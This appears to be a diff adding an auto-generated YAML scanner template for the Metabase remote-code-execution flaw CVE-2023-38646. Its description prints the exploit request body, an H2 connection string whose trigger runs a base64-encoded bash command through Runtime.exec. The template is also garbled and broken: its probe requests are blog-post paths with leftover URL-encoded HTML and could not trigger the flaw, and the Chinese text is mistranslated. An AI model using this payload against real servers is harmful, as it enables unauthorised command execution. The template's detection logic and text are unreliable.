@@ -1,0 +1,144 @@
+Id:
+VulnIde: 'vuln-Tss-5929'
+Name: 'Metabase 远程代码执行漏洞（CVE-2023-38646）'
+CVEId: 'CVE-2023-38646'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/2023/07/22/pre-auth-rce-metabase/）%3C/h1%3E'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/2023/07/22/pre-auth-rce-metabase'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Metabase 远程代码执行漏洞（CVE-2023-38646）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EMetrics中预认证RCE的扩展（UTE-2023-38646）解释了[此处]（https://blog.assetnote.io/2023/07/22/pre-auth-rce-metabase/）%3C/h1%3E
+  %3Cp%3E这帮助我避免了与“数据库已在使用中”相关的错误（以H2和postgre作为引擎）%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E{
+  "token": "TOKEN",
+  "details":
+  {
+   "is_on_demand": false,
+   "is_full_sync": false,
+   "is_sample": false,
+   "cache_ttl": null,
+   "refingerprint": false,
+   "auto_run_queries": true,
+   "schedules":{},
+   "details":
+   {
+   "advanced-options":true,
+   "classname":"org.h2.Driver",
+   "subname": "./metabase.jar;MODE=MSSQLServer;TRACE_LEVEL_SYSTEM_OUT=1\\;CREATE TRIGGER xel BEFORE SELECT ON INFORMATION_SCHEMA.TABLES AS $$//javascript\njava.lang.Runtime.getRuntime().exec('bash -c {echo,BASE64COMMAND}|{base64,-d}|{bash,-i}')\n$$--=x",
+   "subprotocol": "h2"
+   },
+   "engine": "postgres",
+   "name": "x"
+  }}
+  %3C/pre%3E
+  %3Cp%3E由于已从我们的查询中删除了h2引擎，因此我们没有直接使用h2引擎的DB查询%3C/p%3E
+  %3C!-- raw HTML omitted --%3E
+  %3Ch3%3E参考%3C/h3%3E
+  %3Cp%3E%3Ca href="https://blog.assetnote.io/2023/07/22/pre-auth-rce-metabase"%3Ehttps://blog.assetnote.io/2023/07/22/pre-auth-rce-metabase%3C/a%3E%3C/p%3E
+  %3Ch3%3E写为注释，将其视为模糊文档，您必须拥有列举、利用或简单地针对任何目标进行测试的授权%3C/h3%3E
+  %3Ch3%3E欢迎评论和投稿%3C/h3%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  ### E
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-10750）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110750
+  https://github.com/0utl4nder/Another-Metabase-RCE-CVE-2023-38646-
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Metabase 远程代码执行漏洞（CVE-2023-38646）
+    Description: |
+      【语料描述】Metabase 远程代码执行漏洞（CVE-2023-38646）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EMetrics中预认证RCE的扩展（UTE-2023-38646）解释了[此处]（https://blog.assetnote.io/2023/07/22/pre-auth-rce-metabase/）%3C/h1%3E
+      %3Cp%3E这帮助我避免了与“数据库已在使用中”相关的错误（以H2和postgre作为引擎）%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E{
+      "token": "TOKEN",
+      "details":
+      {
+       "is_on_demand": false,
+       "is_full_sync": false,
+       "is_sample": false,
+       "cache_ttl": null,
+       "refingerprint": false,
+       "auto_run_queries": true,
+       "schedules":{},
+       "details":
+       {
+       "advanced-options":true,
+       "classname":"org.h2.Driver",
+       "subname": "./metabase.jar;MODE=MSSQLServer;TRACE_LEVEL_SYSTEM_OUT=1\\;CREATE TRIGGER xel BEFORE SELECT ON INFORMATION_SCHEMA.TABLES AS $$//javascript\njava.lang.Runtime.getRuntime().exec('bash -c {echo,BASE64COMMAND}|{base64,-d}|{bash,-i}')\n$$--=x",
+       "subprotocol": "h2"
+       },
+       "engine": "postgres",
+       "name": "x"
+      }}
+      %3C/pre%3E
+      %3Cp%3E由于已从我们的查询中删除了h2引擎，因此我们没有直接使用h2引擎的DB查询%3C/p%3E
+      %3C!-- raw HTML omitted --%3E
+      %3Ch3%3E参考%3C/h3%3E
+      %3Cp%3E%3Ca href="https://blog.assetnote.io/2023/07/22/pre-auth-rce-metabase"%3Ehttps://blog.assetnote.io/2023/07/22/pre-auth-rce-metabase%3C/a%3E%3C/p%3E
+      %3Ch3%3E写为注释，将其视为模糊文档，您必须拥有列举、利用或简单地针对任何目标进行测试的授权%3C/h3%3E
+      %3Ch3%3E欢迎评论和投稿%3C/h3%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      ### E
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-10750）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-10750)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-10750). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
